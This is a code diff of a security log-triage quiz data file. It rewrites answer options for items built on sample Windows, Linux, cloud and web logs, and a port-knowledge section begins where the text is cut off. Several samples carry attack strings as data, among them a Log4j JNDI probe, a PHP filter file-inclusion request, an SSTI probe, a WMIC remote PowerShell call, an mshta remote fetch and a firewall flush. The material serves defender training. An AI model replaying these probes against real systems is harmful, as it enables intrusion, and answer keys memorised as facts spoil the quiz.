       log: `Dec 20 19:02:44 app04 sudo: www-data : user NOT in sudoers ; TTY=pts/0 ; PWD=/var/www/html ; USER=root ; COMMAND=/bin/sh`,
       options: [
-        "Compromised Web User (www-data) Attempting Sudo Privilege Escalation",
-        "Normal System Administrator Maintenance",
-        "Routine Nginx Worker Reload",
-        "Automated Backup Cron Job"
+        "Compromised web user attempting sudo root shell",
+        "Routine Linux system administrator maintenance",
+        "Scheduled Nginx web worker configuration reload",
+        "Automated nightly database backup cron script"
       ],
-      answer: "Compromised Web User (www-data) Attempting Sudo Privilege Escalation",
+      answer: "Compromised web user attempting sudo root shell",
       why: "The web server user 'www-data' trying to run 'sudo /bin/sh' means an attacker got a shell on the web app and is testing sudo permissions."
     },
     {
       source: "Windows Security Event Log (ID 4697)",
       log: `EventID=4697 | ServiceName=PSEXESVC | ServiceFileName=%SystemRoot%\\PSEXESVC.exe | SubjectUserName=CORP\\compromised_admin`,
       options: [
-        "Remote Execution / Lateral Movement via PsExec",
-        "Normal Windows Print Spooler Startup",
-        "Local Audio Driver Initialization",
-        "Windows Update Orchestrator Task"
+        "Lateral movement remote execution via PsExec",
+        "Routine Windows Print Spooler service startup",
+        "Local workstation audio driver initialization",
+        "Scheduled Windows Update Orchestrator service"
       ],
-      answer: "Remote Execution / Lateral Movement via PsExec",
+      answer: "Lateral movement remote execution via PsExec",
       why: "Event ID 4697 logs a new service installation; 'PSEXESVC' is the signature service created when running PsExec remotely."
     },
     {
       source: "Nginx Access Log",
       log: `10.0.5.12 - - [20/Dec/2026:14:30:00 +0000] "POST /api/v1/auth/refresh HTTP/1.1" 200 412 "-" "MobileApp/3.2.1 (iOS 19.1)"`,
       options: [
-        "Normal Mobile App OAuth Token Refresh",
-        "Credential Stuffing Botnet Attack",
-        "Server-Side Template Injection",
-        "Directory Traversal Exploit"
+        "Routine mobile app OAuth access token refresh",
+        "Automated credential stuffing botnet attack",
+        "Server-Side Template Injection RCE exploit",
+        "Directory path traversal system file download"
       ],
-      answer: "Normal Mobile App OAuth Token Refresh",
+      answer: "Routine mobile app OAuth access token refresh",
       why: "Standard authenticated mobile client refreshing an access token with HTTP 200."
     },
     {
       source: "Zeek Conn Log",
       log: `id.orig_h=10.20.30.40 id.resp_h=185.234.219.11 id.resp_p=8080 proto=tcp duration=3600.02 orig_bytes=842109440 resp_bytes=12040`,
       options: [
-        "Sustained 1-Hour Outbound Upload (~842 MB) to Unfamiliar External IP",
-        "Normal Web Page Download",
-        "Quick DNS Resolution",
-        "NTP Clock Synchronization"
+        "Sustained 1-hour 842 MB outbound exfiltration",
+        "Routine employee web page asset download",
+        "Standard single-packet UDP DNS name lookup",
+        "Automated NTP network clock synchronization"
       ],
-      answer: "Sustained 1-Hour Outbound Upload (~842 MB) to Unfamiliar External IP",
+      answer: "Sustained 1-hour 842 MB outbound exfiltration",
       why: "Massive asymmetric outbound byte count ('orig_bytes=842MB' vs 'resp_bytes=12KB') over a long session indicates data exfiltration."
     },
     {
       source: "Windows Security Event Log (ID 5145)",
       log: `EventID=5145 | ShareName=\\\\*\\ADMIN$ | RelativeTargetName=beacon.exe | SubjectUserName=CORP\\j.doe | SourceAddress=10.12.9.81`,
       options: [
-        "Lateral Movement Staging Malware Binary onto Remote ADMIN$ Share",
-        "Normal User Opening a Shared Word Document on \\\\fileserver\\docs",
-        "Windows Defender Cloud Sync",
-        "Printer Driver Auto-Download"
+        "Lateral movement staging malware on ADMIN$ share",
+        "Routine user opening shared Word file on server",
+        "Scheduled Windows Defender cloud signature sync",
+        "Automated network laser printer driver download"
       ],
-      answer: "Lateral Movement Staging Malware Binary onto Remote ADMIN$ Share",
+      answer: "Lateral movement staging malware on ADMIN$ share",
       why: "Writing an executable ('beacon.exe') to the hidden administrative share 'ADMIN$' is classic lateral movement."
     },
     {
       source: "AWS CloudTrail",
       log: `eventName=PutBucketPublicAccessBlock | requestParameters.PublicAccessBlockConfiguration={"BlockPublicAcls":true,"BlockPublicPolicy":true}`,
       options: [
-        "Benign Security Hardening Enabling S3 Public Access Block",
-        "Attacker Making an S3 Bucket Publicly Readable",
-        "Ransomware Deleting S3 Bucket Versions",
-        "IAM Privilege Escalation"
+        "Benign hardening enabling S3 Public Access Block",
+        "Attacker exposing private S3 bucket to public",
+        "Ransomware deleting S3 object version history",
+        "Unauthorized IAM privilege escalation policy"
       ],
-      answer: "Benign Security Hardening Enabling S3 Public Access Block",
+      answer: "Benign hardening enabling S3 Public Access Block",
       why: "Setting 'BlockPublicAcls: true' and 'BlockPublicPolicy: true' is a defensive security action locking down an S3 bucket."
     },
     {
       source: "Apache Access Log",
       log: `94.102.61.18 - - [20/Dec/2026:05:19:22 +0000] "GET /index.php?page=php://filter/convert.base64-encode/resource=config.php HTTP/1.1" 200 3410`,
       options: [
-        "Local File Inclusion (LFI) Using PHP Filter Wrapper to Steal Source Code",
-        "Normal CSS Stylesheet Request",
-        "Valid File Upload Confirmation",
-        "Standard Search Engine Sitemap Fetch"
+        "LFI using PHP filter wrapper to steal config",
+        "Routine frontend CSS stylesheet asset request",
+        "Valid user profile avatar image upload event",
+        "Standard search engine XML sitemap fetch"
       ],
-      answer: "Local File Inclusion (LFI) Using PHP Filter Wrapper to Steal Source Code",
+      answer: "LFI using PHP filter wrapper to steal config",
       why: "Using 'php://filter/convert.base64-encode/resource=config.php' tricks vulnerable PHP apps into outputting base64-encoded database credentials."
     },
     {
       source: "Sysmon Event ID 13 (RegistryEvent)",
       log: `TargetObject=HKLM\\SYSTEM\\CurrentControlSet\\Control\\SecurityProviders\\WDigest\\UseLogonCredential | Details=DWORD (0x00000001)`,
       options: [
-        "Enabling WDigest Cleartext Password Caching in LSASS Memory",
-        "Enabling BitLocker TPM Protection",
-        "Disabling SMBv1 Protocol",
-        "Configuring Windows Update Active Hours"
+        "Enabling WDigest cleartext password caching",
+        "Enabling BitLocker TPM full-disk encryption",
+        "Disabling legacy SMBv1 network file protocol",
+        "Configuring Windows Update active reboot hours"
       ],
-      answer: "Enabling WDigest Cleartext Password Caching in LSASS Memory",
+      answer: "Enabling WDigest cleartext password caching",
       why: "Setting 'UseLogonCredential=1' forces Windows to store plaintext passwords in memory so Mimikatz can extract them."
     },
     {
       source: "Kubernetes API Server Log",
       log: `verb=get resource=secrets namespace=production user=system:serviceaccount:frontend:default responseStatus=403`,
       options: [
-        "RBAC Blocked Unauthorized Pod Attempt to Read Production Secrets",
-        "Normal Ingress Controller TLS Handshake",
-        "Successful Horizontal Pod Autoscaling",
-        "Routine Node Disk Garbage Collection"
+        "RBAC blocked frontend pod reading prod Secrets",
+        "Routine Ingress controller TLS cert handshake",
+        "Successful Horizontal Pod Autoscaler scale-up",
+        "Scheduled container node disk garbage cleanup"
       ],
-      answer: "RBAC Blocked Unauthorized Pod Attempt to Read Production Secrets",
+      answer: "RBAC blocked frontend pod reading prod Secrets",
       why: "A frontend pod trying to list/get Secrets in the 'production' namespace (blocked with 403) signals post-compromise enumeration."
     },
     {
       source: "Linux /var/log/auth.log",
       log: `Dec 20 10:11:05 db02 sshd[4410]: pam_unix(sshd:session): session closed for user backup_bot`,
       options: [
-        "Normal SSH Session Termination",
-        "SSH Daemon Segfault Crash",
-        "Active Reverse Shell Establishment",
-        "Brute-Force Account Lockout"
+        "Routine automated SSH session termination",
+        "Linux SSH daemon segmentation fault crash",
+        "Active outbound interactive reverse shell",
+        "Brute-force PAM account lockout enforcement"
       ],
-      answer: "Normal SSH Session Termination",
+      answer: "Routine automated SSH session termination",
       why: "Routine log entry recording an automated backup account cleanly closing its SSH session."
     },
     {
       source: "Web Application Firewall (WAF)",
       log: `client_ip=185.191.171.9 method=GET uri=/search?q={{7*7}} response_body_snippet="Results for: 49"`,
       options: [
-        "Successful Server-Side Template Injection (SSTI) Probe",
-        "Normal Arithmetic Calculator Search",
-        "Blocked SQL Injection Attempt",
-        "Valid JSON API Response"
+        "Successful Server-Side Template Injection probe",
+        "Routine user arithmetic calculator web search",
+        "Blocked UNION-based SQL Injection query probe",
+        "Valid REST API JSON search response payload"
       ],
-      answer: "Successful Server-Side Template Injection (SSTI) Probe",
+      answer: "Successful Server-Side Template Injection probe",
       why: "The server evaluating '{{7*7}}' into '49' proves user input is being executed by the backend template engine."
     },
     {
       source: "Windows Security Event Log (ID 4776)",
       log: `EventID=4776 | PackageName=MICROSOFT_AUTHENTICATION_PACKAGE_V1_0 | TargetUserName=admin | SourceWorkstation=KALI-VM | ErrorCode=0xC000006A`,
       options: [
-        "NTLM Authentication Failure (Wrong Password) from Suspicious Hostname 'KALI-VM'",
-        "Normal Domain Controller Group Policy Sync",
-        "Successful SmartCard MFA Sign-In",
-        "Routine BitLocker Key Rotation"
+        "NTLM logon failure from suspicious KALI-VM host",
+        "Routine Domain Controller Group Policy sync",
+        "Successful hardware SmartCard MFA sign-in",
+        "Scheduled BitLocker recovery key rotation job"
       ],
-      answer: "NTLM Authentication Failure (Wrong Password) from Suspicious Hostname 'KALI-VM'",
+      answer: "NTLM logon failure from suspicious KALI-VM host",
       why: "Event ID 4776 with status 0xC000006A (bad password) originating from a workstation named 'KALI-VM' indicates active password guessing."
     },
     {
       source: "DNS Resolver Log",
       log: `client=10.18.1.44 query=digicert.com type=A response=93.184.220.29`,
       options: [
-        "Normal TLS Certificate Revocation (OCSP) Check",
-        "DGA Malware C2 Beacon",
-        "DNS Amplification Attack",
-        "Unauthorized Zone Transfer"
+        "Routine TLS certificate revocation OCSP check",
+        "Malware Domain Generation Algorithm C2 beacon",
+        "Volumetric DNS amplification reflection flood",
+        "Unauthorized authoritative DNS zone transfer"
       ],
-      answer: "Normal TLS Certificate Revocation (OCSP) Check",
+      answer: "Routine TLS certificate revocation OCSP check",
       why: "Browsers and operating systems routinely query 'digicert.com' to verify TLS certificates aren't revoked."
     },
     {
       source: "Firewall Egress Log",
       log: `SRC=10.50.1.12 DST=198.51.100.230 PROTO=TCP SPT=51200 DPT=3333 ACTION=ALLOW BYTES=9840`,
       options: [
-        "Cryptominer Connecting to Stratum Mining Pool Port (TCP 3333)",
-        "Normal HTTPS Web Traffic",
-        "Internal Kerberos Ticket Renewal",
-        "Routine NTP Time Sync"
+        "Cryptominer connecting to Stratum port 3333",
+        "Routine encrypted HTTPS web browser session",
+        "Internal Active Directory Kerberos ticket sync",
+        "Automated NTP network clock synchronization"
       ],
-      answer: "Cryptominer Connecting to Stratum Mining Pool Port (TCP 3333)",
+      answer: "Cryptominer connecting to Stratum port 3333",
       why: "TCP port 3333 is the standard Stratum protocol port used by unauthorized crypto-miners."
     },
     {
       source: "AWS CloudTrail",
       log: `eventName=AuthorizeSecurityGroupIngress | requestParameters.ipPermissions={"fromPort":22,"toPort":22,"ipProtocol":"tcp","ipRanges":["0.0.0.0/0"]}`,
       options: [
-        "Security Group Misconfiguration Exposing SSH (Port 22) to Entire Internet",
-        "Normal Internal Load Balancer Health Check",
-        "Enabling CloudFront HTTPS Redirect",
-        "Closing Unused Firewall Ports"
+        "Security group exposing SSH port 22 to internet",
+        "Routine internal load balancer health check",
+        "Enabling CloudFront HTTPS redirect enforcement",
+        "Closing unused perimeter firewall ingress ports"
       ],
-      answer: "Security Group Misconfiguration Exposing SSH (Port 22) to Entire Internet",
+      answer: "Security group exposing SSH port 22 to internet",
       why: "Adding an ingress rule allowing '0.0.0.0/0' on TCP port 22 opens SSH administration directly to the public internet."
     },
     {
       source: "Sysmon Event ID 7 (ImageLoaded)",
       log: `Image=C:\\Program Files\\VendorApp\\app.exe | ImageLoaded=C:\\Program Files\\VendorApp\\version.dll | Signed=false`,
       options: [
-        "DLL Search-Order Hijacking / Side-Loading Unsigned DLL",
-        "Normal Signed Microsoft Windows Update",
-        "Routine Printer Spooler Startup",
-        "Chrome Browser Extension Update"
+        "DLL search-order hijacking loading unsigned DLL",
+        "Routine signed Microsoft Windows Update patch",
+        "Standard Windows Print Spooler initialization",
+        "Automated Chrome browser extension background sync"
       ],
-      answer: "DLL Search-Order Hijacking / Side-Loading Unsigned DLL",
+      answer: "DLL search-order hijacking loading unsigned DLL",
       why: "An unsigned 'version.dll' loaded from an application folder instead of System32 is a classic DLL side-loading technique."
     },
     {
       source: "Nginx Access Log",
       log: `10.0.2.15 - - [20/Dec/2026:13:00:01 +0000] "GET /metrics HTTP/1.1" 200 18420 "-" "Prometheus/2.51.0"`,
       options: [
-        "Normal Prometheus Monitoring Metrics Scrape",
-        "Automated Nikto Vulnerability Scan",
-        "SQL Injection Data Dump",
-        "Slowloris Denial of Service"
+        "Routine Prometheus monitoring metrics scrape",
+        "Automated Nikto web vulnerability scan sweep",
+        "Boolean-based SQL Injection database table dump",
+        "Slowloris HTTP connection exhaustion DoS attack"
       ],
-      answer: "Normal Prometheus Monitoring Metrics Scrape",
+      answer: "Routine Prometheus monitoring metrics scrape",
       why: "Internal monitoring server ('Prometheus/2.51.0') scraping '/metrics' is routine observability telemetry."
     },
     {
       source: "Windows Security Event Log (ID 4722)",
       log: `EventID=4722 | TargetUserName=Guest | SubjectUserName=CORP\\iis_svc | Message="A user account was enabled."`,
       options: [
-        "Suspicious Re-Enabling of Built-In Guest Account by Service Principal",
-        "Normal Employee Password Reset",
-        "Workstation Reboot After Patching",
-        "New BitLocker PIN Configured"
+        "Suspicious enabling of built-in Guest account",
+        "Routine helpdesk employee password reset",
+        "Scheduled workstation reboot after OS patching",
+        "New BitLocker full-disk encryption PIN setup"
       ],
-      answer: "Suspicious Re-Enabling of Built-In Guest Account by Service Principal",
+      answer: "Suspicious enabling of built-in Guest account",
       why: "Event ID 4722 logs an account being enabled; re-enabling the built-in Guest account via a web service account is a persistence tactic."
     },
     {
       source: "Linux auditd Log",
       log: `type=SYSCALL msg=audit(1734739910.44:2210): comm="chmod" a0="4755" a1="/tmp/.hidden_bash" uid=0`,
       options: [
-        "Setting SUID Bit (4755) on Hidden Binary for Privilege Escalation Persistence",
-        "Normal Log File Rotation",
-        "Routine Package Manager Cache Cleanup",
-        "Standard Systemd Service Reload"
+        "Setting SUID bit on hidden binary for root",
+        "Routine scheduled system logrotate cleanup",
+        "Standard apt package manager cache maintenance",
+        "Authorized systemd web service config reload"
       ],
-      answer: "Setting SUID Bit (4755) on Hidden Binary for Privilege Escalation Persistence",
+      answer: "Setting SUID bit on hidden binary for root",
       why: "Running 'chmod 4755' sets the SUID bit so any low-privilege user running '/tmp/.hidden_bash' executes it as root."
     },
     {
       source: "Okta System Log",
       log: `eventType=user.mfa.factor.activate | actor=j.smith@company.com | target=SMS_FACTOR | client.ipAddress=185.220.101.99 | outcome=SUCCESS`,
       options: [
-        "Attacker Registering Rogue MFA Factor After Credential Compromise",
-        "Normal Password Expiration Notification",
-        "Routine SSO App Tile Click",
-        "Automated HR Offboarding Sync"
+        "Attacker enrolling rogue MFA factor via Tor IP",
+        "Routine password expiration reminder notice",
+        "Standard employee SSO application tile click",
+        "Automated HR offboarding account suspension"
       ],
-      answer: "Attacker Registering Rogue MFA Factor After Credential Compromise",
+      answer: "Attacker enrolling rogue MFA factor via Tor IP",
       why: "Once attackers phish a password, they immediately enroll their own MFA device to lock in persistent access."
     },
     {
       source: "DHCP / ARP Switch Security Log",
       log: `%SW_DAI-4-DHCP_SNOOPING_DENY: 1 Invalid ARPs (Req) on Gi1/0/14, vlan 10.([000c.29aa.11bb/10.10.10.1])`,
       options: [
-        "Dynamic ARP Inspection Blocked ARP Spoofing Impersonating Default Gateway",
-        "Normal Wi-Fi Roaming Handover",
-        "Routine Spanning Tree Topology Change",
-        "Valid IPv6 Neighbor Discovery"
+        "DAI blocked ARP spoofing impersonating gateway",
+        "Routine enterprise wireless AP roaming handover",
+        "Scheduled Spanning Tree topology convergence",
+        "Valid IPv6 Neighbor Discovery router solicit"
       ],
-      answer: "Dynamic ARP Inspection Blocked ARP Spoofing Impersonating Default Gateway",
+      answer: "DAI blocked ARP spoofing impersonating gateway",
       why: "A host on port Gi1/0/14 claiming to own the gateway IP (10.10.10.1) is an active ARP spoofing / MitM attempt."
     },
     {
       source: "Apache Access Log",
       log: `198.51.100.71 - - [20/Dec/2026:21:14:09 +0000] "POST /vendor/phpunit/src/Util/PHP/eval-stdin.php HTTP/1.1" 200 84`,
       options: [
-        "Exploitation of Exposed PHPUnit RCE Vulnerability (CVE-2017-9841)",
-        "Normal Composer Dependency Check",
-        "Valid User Avatar Upload",
-        "Routine Sitemap XML Fetch"
+        "Exploitation of exposed PHPUnit RCE vulnerability",
+        "Routine Composer PHP package dependency check",
+        "Valid user profile avatar image upload POST",
+        "Automated search engine XML sitemap fetch"
       ],
-      answer: "Exploitation of Exposed PHPUnit RCE Vulnerability (CVE-2017-9841)",
+      answer: "Exploitation of exposed PHPUnit RCE vulnerability",
       why: "HTTP 200 on POST requests to PHPUnit's 'eval-stdin.php' indicates arbitrary PHP code execution."
     },
     {
       source: "Windows Security Event Log (ID 4624)",
       log: `EventID=4624 | AccountName=ANONYMOUS LOGON | LogonType=3 | SourceNetworkAddress=10.10.5.91`,
       options: [
-        "Null Session / Anonymous SMB Enumeration Probe",
-        "Normal Interactive Desktop Sign-In",
-        "Scheduled Windows Update Download",
-        "Authenticated Kerberos Ticket Renewal"
+        "Null session anonymous SMB enumeration probe",
+        "Routine interactive workstation desktop sign-in",
+        "Scheduled Windows Update offline patch sync",
+        "Authenticated Kerberos TGT ticket renewal"
       ],
-      answer: "Null Session / Anonymous SMB Enumeration Probe",
+      answer: "Null session anonymous SMB enumeration probe",
       why: "Network logons as 'ANONYMOUS LOGON' indicate tools like enum4linux or CrackMapExec probing SMB shares."
     },
     {
       source: "Cloudflare WAF Event",
       log: `action=managed_challenge rule="HTTP DDoS Attack Protection" requests_per_second=48200 target_uri="/api/v1/search"`,
       options: [
-        "Layer 7 HTTP Flood DDoS Mitigated at Edge",
-        "Normal Single-User Page Refresh",
-        "Internal Database Backup Sync",
-        "Valid Webhook Delivery"
+        "Layer 7 HTTP flood DDoS mitigated at edge",
+        "Routine single-user browser page refresh",
+        "Scheduled internal database replica backup",
+        "Valid third-party Stripe payment webhook"
       ],
-      answer: "Layer 7 HTTP Flood DDoS Mitigated at Edge",
+      answer: "Layer 7 HTTP flood DDoS mitigated at edge",
       why: "48,200 requests/second hitting a resource-intensive search endpoint is an application-layer DDoS flood."
     },
     {
       source: "Sysmon Event ID 1 (ProcessCreate)",
       log: `Image=C:\\Windows\\System32\\wbem\\WMIC.exe | CommandLine=wmic /node:10.10.4.22 process call create "powershell.exe -enc ..."`,
       options: [
-        "Remote Process Execution via WMIC (Lateral Movement)",
-        "Normal Windows System Restore Point Creation",
-        "Local Disk Defragmentation Schedule",
-        "Standard Outlook Spellcheck Launch"
+        "Remote process execution via WMIC lateral move",
+        "Routine Windows System Restore checkpoint job",
+        "Scheduled local hard drive defragmentation",
+        "Standard Outlook desktop spellcheck launch"
       ],
-      answer: "Remote Process Execution via WMIC (Lateral Movement)",
+      answer: "Remote process execution via WMIC lateral move",
       why: "Using 'wmic /node:<IP> process call create' launches encoded PowerShell remotely on another workstation."
     },
     {
       source: "Linux /var/log/syslog",
       log: `Dec 20 06:25:01 web01 CRON[11022]: (root) CMD (test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.daily ))`,
       options: [
-        "Normal Debian/Ubuntu Daily Maintenance Cron Execution",
-        "Unauthorized Rootkit Persistence Script",
-        "Active Reverse Shell Callback",
-        "Kernel Panic Memory Dump"
+        "Routine Debian daily maintenance cron run",
+        "Unauthorized kernel rootkit persistence script",
+        "Active outbound interactive reverse shell",
+        "Linux kernel panic memory core dump crash"
       ],
-      answer: "Normal Debian/Ubuntu Daily Maintenance Cron Execution",
+      answer: "Routine Debian daily maintenance cron run",
       why: "Standard built-in '/etc/crontab' line that runs daily maintenance scripts at 6:25 AM."
     },
     {
       source: "AWS CloudTrail",
       log: `eventName=GetSecretValue | secretId=prod/stripe/live_api_key | userIdentity.arn=arn:aws:iam::123456789012:role/ecs-payment-task | sourceIPAddress=10.0.12.8`,
       options: [
-        "Normal Microservice Fetching Its Own API Secret at Startup",
-        "External Attacker Dumping All Secrets Manager Keys",
-        "Public S3 Bucket Exposure",
-        "CloudTrail Logging Tampering"
+        "Routine microservice fetching its own API key",
+        "External attacker dumping all Secrets Manager",
+        "Public S3 storage bucket permission exposure",
+        "Unauthorized CloudTrail audit log tampering"
       ],
-      answer: "Normal Microservice Fetching Its Own API Secret at Startup",
+      answer: "Routine microservice fetching its own API key",
       why: "The production payment ECS task role retrieving its own Stripe secret from an internal private IP is expected behavior."
     },
     {
       source: "Web Access Log",
       log: `45.95.147.20 - - [20/Dec/2026:18:40:12 +0000] "GET / HTTP/1.1" 200 9412 "-" "\${jndi:dns://canary.interact.sh/a}"`,
       options: [
-        "Log4j / JNDI Vulnerability Scanning Probe",
-        "Normal Safari Browser Homepage Visit",
-        "Valid RSS Feed Reader Request",
-        "Routine CDN Cache Warmup"
+        "Log4j JNDI vulnerability scanning canary probe",
+        "Routine Safari mobile browser homepage visit",
+        "Valid RSS feed aggregator reader request",
+        "Automated CDN edge cache warmup health check"
       ],
-      answer: "Log4j / JNDI Vulnerability Scanning Probe",
+      answer: "Log4j JNDI vulnerability scanning canary probe",
       why: "Injecting '${jndi:dns://...}' into the User-Agent header tests whether the server is vulnerable to Log4Shell."
     },
     {
       source: "Windows Security Event Log (ID 4732)",
       log: `EventID=4732 | SubjectUserName=CORP\\helpdesk01 | MemberName=CN=j.doe,CN=Users,DC=corp,DC=local | TargetUserName=Administrators`,
       options: [
-        "User Added to Local Administrators Group",
-        "Normal Printer Queue Pause",
-        "User Changing Screen Resolution",
-        "Routine Windows Time Sync"
+        "User added to local Administrators group",
+        "Routine network printer queue pause action",
+        "Employee adjusting desktop display resolution",
+        "Scheduled Windows Time clock synchronization"
       ],
-      answer: "User Added to Local Administrators Group",
+      answer: "User added to local Administrators group",
       why: "Event ID 4732 tracks additions to security-enabled local groups such as 'Administrators'."
     },
     {
       source: "Zeek SMTP Log",
       log: `mailfrom=ceo-urgent@micros0ft-support.com rcptto=payroll@company.com subject="Urgent Wire Transfer" attachment=invoice.iso`,
       options: [
-        "Spoofed Domain BEC + Malicious ISO Attachment Delivery",
-        "Normal Internal Payroll Approval",
-        "Routine SaaS Billing Receipt",
-        "Automated Calendar Invite"
+        "Spoofed domain BEC with malicious ISO file",
+        "Routine internal payroll approval workflow",
+        "Standard monthly SaaS subscription receipt",
+        "Automated corporate calendar meeting invite"
       ],
-      answer: "Spoofed Domain BEC + Malicious ISO Attachment Delivery",
+      answer: "Spoofed domain BEC with malicious ISO file",
       why: "Typosquatted sender domain paired with a disk image ('.iso') attachment is high-confidence malware/BEC."
     },
     {
       source: "Linux auditd Log",
       log: `type=SYSCALL msg=audit(1734742001.12:3091): comm="iptables" a0="-F" uid=0`,
       options: [
-        "Flushing All Host Firewall Rules (Impair Defenses)",
-        "Normal SSH Key Login",
-        "Routine Disk Usage Check",
-        "Standard DNS Resolver Lookup"
+        "Flushing all host firewall rules (impairing)",
+        "Routine authorized SSH public-key logon",
+        "Scheduled server disk space capacity check",
+        "Standard recursive DNS resolver name lookup"
       ],
-      answer: "Flushing All Host Firewall Rules (Impair Defenses)",
+      answer: "Flushing all host firewall rules (impairing)",
       why: "Running 'iptables -F' wipes all active Linux firewall rules, exposing previously filtered ports."
     },
     {
       source: "Windows Security Event Log (ID 4624)",
       log: `EventID=4624 | AccountName=d.vance | LogonType=3 | AuthenticationPackageName=NTLM | KeyLength=0 | SourceNetworkAddress=10.10.8.14`,
       options: [
-        "Potential Pass-the-Hash Lateral Movement (NTLM Network Logon with KeyLength 0)",
-        "Normal Interactive SmartCard Login",
-        "Routine Windows Update Reboot",
-        "Local Screensaver Unlock"
+        "Potential Pass-the-Hash NTLM network logon",
+        "Routine interactive hardware SmartCard logon",
+        "Scheduled Windows Update maintenance reboot",
+        "Local workstation desktop screensaver unlock"
       ],
-      answer: "Potential Pass-the-Hash Lateral Movement (NTLM Network Logon with KeyLength 0)",
+      answer: "Potential Pass-the-Hash NTLM network logon",
       why: "LogonType 3 using NTLM (instead of Kerberos) with KeyLength=0 from a peer workstation is a classic Pass-the-Hash indicator."
     },
     {
       source: "Kubernetes Audit Log",
       log: `verb=create resource=pods/exec namespace=production name=api-pod-7f9a user=admin@company.com command=["/bin/sh"]`,
       options: [
-        "Interactive Shell Opened Inside Production Container",
-        "Normal Container Health Probe",
-        "Automated Image Pull from Registry",
-        "Routine Horizontal Pod Scale-Down"
+        "Interactive shell opened inside prod container",
+        "Routine container liveness HTTP health probe",
+        "Automated Docker image pull from registry",
+        "Scheduled Horizontal Pod Autoscaler scale-in"
       ],
-      answer: "Interactive Shell Opened Inside Production Container",
+      answer: "Interactive shell opened inside prod container",
       why: "'pods/exec' launching '/bin/sh' inside a live production container warrants verification to ensure authorized debugging vs. compromise."
     },
     {
       source: "Firewall Traffic Log",
       log: `SRC=10.10.1.25 DST=224.0.0.251 PROTO=UDP SPT=5353 DPT=5353 ACTION=ALLOW BYTES=118`,
       options: [
-        "Normal Multicast DNS (mDNS / Bonjour) Local Service Discovery",
-        "External C2 Data Exfiltration",
-        "Inbound SQL Injection Attack",
-        "BGP Route Hijack"
+        "Routine multicast DNS local service discovery",
+        "Outbound C2 malware data exfiltration tunnel",
+        "Inbound UNION-based SQL Injection web attack",
+        "Upstream ISP BGP routing table hijack event"
       ],
-      answer: "Normal Multicast DNS (mDNS / Bonjour) Local Service Discovery",
+      answer: "Routine multicast DNS local service discovery",
       why: "UDP port 5353 to multicast group 224.0.0.251 is standard local mDNS discovery used by macOS/Windows/printers."
     },
     {
       source: "AWS GuardDuty Finding",
       log: `Type: UnauthorizedAccess:IAMUser/InstanceCredentialExfiltration.OutsideAWS | Principal: arn:aws:sts::123456789012:assumed-role/WebServerRole | RemoteIP: 91.132.44.10`,
       options: [
-        "Stolen EC2 Instance Role Credentials Used Outside AWS Infrastructure",
-        "Normal EC2 Instance Talking to S3 in Same Region",
-        "Routine CloudWatch Log Delivery",
-        "Scheduled RDS Snapshot Backup"
+        "Stolen EC2 IAM role credentials used externally",
+        "Routine EC2 instance accessing S3 in-region",
+        "Scheduled CloudWatch audit log delivery sync",
+        "Automated RDS database snapshot backup job"
       ],
-      answer: "Stolen EC2 Instance Role Credentials Used Outside AWS Infrastructure",
+      answer: "Stolen EC2 IAM role credentials used externally",
       why: "Temporary EC2 role credentials should only ever be used from inside AWS; seeing them used from an external IP proves SSRF/credential theft."
     },
     {
       source: "Web Access Log",
       log: `10.0.1.99 - - [20/Dec/2026:16:00:00 +0000] "GET /favicon.ico HTTP/1.1" 200 1150 "https://company.com" "Mozilla/5.0"`,
       options: [
-        "Normal Browser Website Icon Request",
-        "Web Shell Command Execution",
-        "Cross-Site Scripting Payload",
-        "Directory Brute-Force Attack"
+        "Routine browser website favicon icon request",
+        "Malicious PHP web shell command execution",
+        "Reflected Cross-Site Scripting cookie payload",
+        "Automated web directory brute-force scan"
       ],
-      answer: "Normal Browser Website Icon Request",
+      answer: "Routine browser website favicon icon request",
       why: "Browsers automatically request '/favicon.ico' when loading any web page."
     },
     {
       source: "Sysmon Event ID 1 (ProcessCreate)",
       log: `Image=C:\\Windows\\System32\\mshta.exe | CommandLine=mshta.exe http://198.51.100`,
       options: [
-        "LOLBin Execution of Remote Malicious HTML Application (HTA)",
-        "Normal Microsoft Word Document Save",
-        "Routine Windows Defender Update",
-        "Standard PDF Printer Spooling"
+        "LOLBin execution of remote malicious HTA file",
+        "Routine Microsoft Word document file save",
+        "Scheduled Windows Defender signature update",
+        "Standard PDF network print spooler job"
       ],
-      answer: "LOLBin Execution of Remote Malicious HTML Application (HTA)",
+      answer: "LOLBin execution of remote malicious HTA file",
       why: "'mshta.exe' fetching and executing a remote '.hta' file over HTTP is a classic Living-off-the-Land malware execution vector."
-    }
-      ,{
+    },
+    {
       source: "Windows Security Event Log (ID 4624)",
       log: `EventID=4624 | AccountName=krbtgt | LogonType=3 | SourceNetworkAddress=10.10.14.99 | WorkstationName=WS-FINANCE-04`,
       options: [
-        "Golden Ticket / Forged Kerberos TGT Activity on Workstation",
-        "Normal Domain Controller SYSVOL Replication",
-        "Scheduled Windows Update Check",
-        "Standard Local SmartCard Sign-In"
+        "Golden Ticket forged Kerberos TGT activity",
+        "Routine Domain Controller SYSVOL replication",
+        "Scheduled Windows Update cumulative patch check",
+        "Standard local hardware SmartCard sign-in"
       ],
-      answer: "Golden Ticket / Forged Kerberos TGT Activity on Workstation",
+      answer: "Golden Ticket forged Kerberos TGT activity",
       why: "The built-in 'krbtgt' service account should never appear authenticating interactively or over the network from a finance workstation."
     }
   ],
    port: [
     {
       prompt: "TCP Port 22 is open on a Linux bastion host. Which service is listening?",
-      options: ["SSH (Secure Shell)", "Telnet", "SMTP", "DNS"],
-      answer: "SSH (Secure Shell)",
+      options: [
+        "SSH encrypted remote shell administration",
+        "Telnet cleartext remote terminal access",
+        "SMTP unauthenticated email relay transfer",
+        "DNS recursive domain name resolution"
+      ],
+      answer: "SSH encrypted remote shell administration",
       why: "TCP 22 is the standard port for encrypted remote administration via SSH."
     },
     {
       prompt: "An external vulnerability scan finds TCP Port 23 open on a legacy network switch. Why is this a critical finding?",
-      options: ["Telnet transmits usernames and passwords in cleartext", "HTTPS certificates are expired", "DNS zone transfers are enabled", "ICMP pings are blocked"],
-      answer: "Telnet transmits usernames and passwords in cleartext",
+      options: [
+        "Telnet transmits credentials in cleartext",
+        "HTTPS TLS certificates are expired today",
+        "DNS zone transfers are open to everyone",
+        "ICMP echo ping packets are blocked here"
+      ],
+      answer: "Telnet transmits credentials in cleartext",
       why: "Telnet (TCP 23) sends all keystrokes and credentials unencrypted over the wire; replace it with SSH (TCP 22)."
     },
     {
